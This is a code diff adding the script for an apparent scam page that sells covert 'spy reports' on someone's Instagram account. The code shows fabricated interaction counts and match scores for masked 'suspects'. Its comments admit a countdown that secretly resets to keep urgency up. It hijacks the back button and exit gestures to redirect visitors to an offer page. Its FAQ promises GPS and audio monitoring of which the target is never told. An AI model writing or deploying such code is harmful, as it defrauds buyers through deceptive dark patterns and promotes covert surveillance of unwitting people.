+        var list = (window.InstaPeople ? window.InstaPeople.getSuspects(4) : []).filter(function (u) { return u && u.username; });
+        if (!list.length) return;
+        var host = el('contactsList'); if (!host) return;
+        function mask(u) {
+            var base = (u.full_name || u.username || 'user').trim();
+            var parts = base.split(/\s+/);
+            return (parts[0] || 'user').slice(0, 3) + '***' + (parts.length > 1 ? ' ' + parts[parts.length - 1] : '');
+        }
+        var subs = ['38 private interactions', '24 late-night messages', '17 story replies', '12 shared media'];
+        var html = '';
+        list.slice(0, 4).forEach(function (u, i) {
+            var fb = (window.initialsAvatar ? window.initialsAvatar(u.username || u.full_name || 'user') : (window.PLACEHOLDER_AVATAR || ''));
+            var av = (IG.getProxyImageUrl ? IG.getProxyImageUrl(u.profile_pic_url) : u.profile_pic_url) || fb;
+            html += '<div class="contact-row">' +
+                '<div class="contact-av"><img src="' + av + '" alt="" onerror="this.onerror=null;this.src=\'' + fb + '\'"><span class="clk">🔒</span></div>' +
+                '<div class="contact-body"><div class="contact-name' + (window.InstaPeople && InstaPeople.isFake && InstaPeople.isFake(u) ? ' zs-fake-name' : '') + '">' + mask(u) + '</div><div class="contact-sub">' + subs[i % subs.length] + '</div></div>' +
+                '<span class="contact-score">' + (98 - i * 7) + '% match</span>' +
+            '</div>';
+        });
+        host.innerHTML = html;
+        Array.prototype.forEach.call(host.querySelectorAll('.contact-row'), function (r) { r.addEventListener('click', window.scrollToPlans); });
+        var card = el('contactsCard'); if (card) card.style.display = '';
+        })();
+
+    // Audio waveforms (random bars)
+    ['w1', 'w2', 'w3'].forEach(function (id) {
+        var host = el(id); if (!host) return;
+        for (var i = 0; i < 34; i++) {
+            var b = document.createElement('i');
+            b.style.height = (25 + Math.round(Math.random() * 70)) + '%';
+            host.appendChild(b);
+        }
+    });
+
+    // Prices from public config (fallback 37/67)
+    function applyPrices(p) {
+        if (!p) return;
+        if (el('priceBasic')) el('priceBasic').textContent = Math.round(p.basic);
+        if (el('priceComplete')) el('priceComplete').textContent = Math.round(p.complete);
+        document.querySelectorAll('.pb').forEach(function (n) { n.textContent = Math.round(p.basic); });
+        document.querySelectorAll('.pc').forEach(function (n) { n.textContent = Math.round(p.complete); });
+    }
+    if (window.INSTA_PRICES) applyPrices(window.INSTA_PRICES);
+    document.addEventListener('insta:prices', function (e) { applyPrices(e.detail); });
+
+    // Today's date
+    try { el('today').textContent = new Date().toLocaleDateString('en-US', { year: 'numeric', month: 'long', day: 'numeric' }); } catch (e) {}
+
+    // Report countdown (does not leave the page; it IS the final page).
+    // Nunca deve chegar/nascer em 00:00 (parece bug e mata a urgencia). Ao
+    // chegar (ou nascer) com pouco tempo, reinicia uma nova janela de 10min.
+    (function timer() {
+        var KEY = 'insta_report_deadline';
+        var WINDOW = 10 * 60 * 1000;
+        function fresh() { var t = Date.now() + WINDOW; localStorage.setItem(KEY, String(t)); return t; }
+        var deadline = parseInt(localStorage.getItem(KEY) || '0', 10);
+        if (!deadline || (deadline - Date.now()) < 60000) deadline = fresh();
+        var cd = el('countdown');
+        function upd() {
+            var left = deadline - Date.now();
+            if (left <= 0) { deadline = fresh(); left = deadline - Date.now(); }
+            var m = Math.floor(left / 60000), s = Math.floor((left % 60000) / 1000);
+            if (cd) cd.textContent = (m < 10 ? '0' + m : m) + ':' + (s < 10 ? '0' + s : s);
+            setTimeout(upd, 1000);
+        }
+        upd();
+        })();
+
+    // Price-lock countdown (per session): reforca a urgencia do preco atual.
+    (function priceLock() {
+        var KEY = 'insta_price_deadline';
+        var clock = el('priceLock');
+        if (!clock) return;
+        var deadline = parseInt(localStorage.getItem(KEY) || '0', 10);
+        if (!deadline) { deadline = Date.now() + 15 * 60 * 1000; localStorage.setItem(KEY, String(deadline)); }
+        var row = el('priceLockRow'), label = el('priceLockLabel');
+        function upd() {
+            var left = Math.max(0, deadline - Date.now());
+            var m = Math.floor(left / 60000), s = Math.floor((left % 60000) / 1000);
+            clock.textContent = (m < 10 ? '0' + m : m) + ':' + (s < 10 ? '0' + s : s);
+            if (left <= 0) {
+                clock.textContent = 'Expiring';
+                if (row) row.classList.add('expired');
+                if (label) label.textContent = '⚠️ Your discount is expiring — secure $67 now before it goes back to full price';
+            return;
+        }
+            setTimeout(upd, 1000);
+        }
+        upd();
+    })();
+
+    // Video testimonials: tap reveals the full written quote (transcript)
+    Array.prototype.forEach.call(document.querySelectorAll('.vid'), function (v) {
+        v.addEventListener('click', function () {
+            var q = v.getAttribute('data-quote'); if (!q) return;
+            var qEl = v.querySelector('.v-quote'); if (qEl) qEl.textContent = '\u201C' + q + '\u201D';
+            var play = v.querySelector('.v-play'); if (play) play.textContent = '\u2016';
+            if (window.buzz) window.buzz(10);
+        });
+    });
+
+    // ── BACKREDIRECT: tentativa de sair → página de oferta com desconto ──
+    // Dispara em: botão voltar (popstate), pull-down no topo (mobile) e
+    // mouse saindo pelo topo (desktop). SÓ depois que a pessoa viu o preço
+    // (senão ela nem sabe do que está "desistindo"). Flag em sessionStorage
+    // evita loop quando ela volta do backredirect pelo "No thanks".
+    (function backredirect() {
+        var FLAG = 'insta_going_br', OFFER = 'backredirect.html';
+        try { sessionStorage.removeItem(FLAG); } catch (e) {}
+
+        function offerUrl() {
+            var qs = location.search || '';
+            // garante que o @alvo e o nome sigam na URL (o backredirect também lê o localStorage)
+            try {
+                var u = new URLSearchParams(qs);
+                var tg = localStorage.getItem('instagram_username') || localStorage.getItem('espionado_username');
+                if (tg && !u.has('insta_user')) u.set('insta_user', tg.replace(/^@+/, ''));
+                qs = u.toString() ? '?' + u.toString().replace(/%7C/gi, '|') : '';
+            } catch (e) {}
+            return OFFER + qs;
+        }
+        function go() {
+            try { if (sessionStorage.getItem(FLAG) === '1') return; sessionStorage.setItem(FLAG, '1'); } catch (e) {}
+            if (window.buzz) window.buzz([20, 40, 20]);
+            window.location.href = offerUrl();
+        }
+
+        // Guard: viu o preço? (botão de compra ≥25% visível)
+        var saw = false;
+        try { if (sessionStorage.getItem('insta_saw_price') === '1') saw = true; } catch (e) {}
+        function markSaw() { saw = true; try { sessionStorage.setItem('insta_saw_price', '1'); } catch (e) {} }
+        (function watchPrice() {
+            var target = document.querySelector('[data-checkout]');
+            if (!target || saw) return;
+            if ('IntersectionObserver' in window) {
+                var io = new IntersectionObserver(function (es) {
+                    es.forEach(function (en) { if (en.isIntersecting && en.intersectionRatio >= 0.25) { markSaw(); try { io.disconnect(); } catch (e) {} } });
+                }, { threshold: [0.25, 0.5] });
+                io.observe(target);
+            } else { markSaw(); }
+        })();
+
+        // Armadilha de histórico: o "voltar" cai no popstate desta página
+        function trap() { try { history.pushState({ br: 1, t: Date.now() }, '', location.href); } catch (e) {} }
+        trap(); setTimeout(trap, 50); setTimeout(trap, 200); setTimeout(trap, 500);
+        window.addEventListener('popstate', function () { trap(); if (saw) go(); });
+
+        var armed = false; setTimeout(function () { armed = true; }, 2500);
+        // Desktop: mouse sai pelo topo
+        document.addEventListener('mouseout', function (e) { if (armed && saw && e.clientY <= 0 && !e.relatedTarget) go(); });
+        // Mobile: pull-down no topo da página
+        var ty = 0;
+        document.addEventListener('touchstart', function (e) { if (e.touches && e.touches[0]) ty = e.touches[0].clientY; }, { passive: true });
+        document.addEventListener('touchmove', function (e) {
+            if (!armed || !saw || !e.touches || !e.touches[0]) return;
+            if (e.touches[0].clientY - ty > 120 && window.scrollY < 10) go();
+        }, { passive: true });
+    })();
+
+    // FAQ
+    var FAQ = [
+        ['How long do I have access?', 'Basic gives you 30 days of access. Complete is lifetime — plus real-time monitoring, GPS, audio and future updates.'],
+        ['Does it work on any phone?', 'Yes — the report is generated on our servers, so it works from any device with a browser.'],
+        ['Will the person find out I\u2019m monitoring them?', 'No. The process is 100% discreet and the target is never notified.'],
+        ['Do I need to install an app?', 'No installation needed. Everything runs online through your account.'],
+        ['What if I need support?', 'Complete includes priority support. Just reply to your confirmation email and our team will help.']
+    ];
+    (function renderFaq() {
+        var host = el('faq');
+        FAQ.forEach(function (row) {
+            var item = document.createElement('div'); item.className = 'faq-item';
+            item.innerHTML = '<div class="faq-q">' + row[0] + '<span class="faq-ic">+</span></div><div class="faq-a">' + row[1] + '</div>';
+            item.querySelector('.faq-q').addEventListener('click', function () { item.classList.toggle('open'); });
+            host.appendChild(item);
+        });
+    })();
+        })();
+    </script>
+
+</body>
+</html>
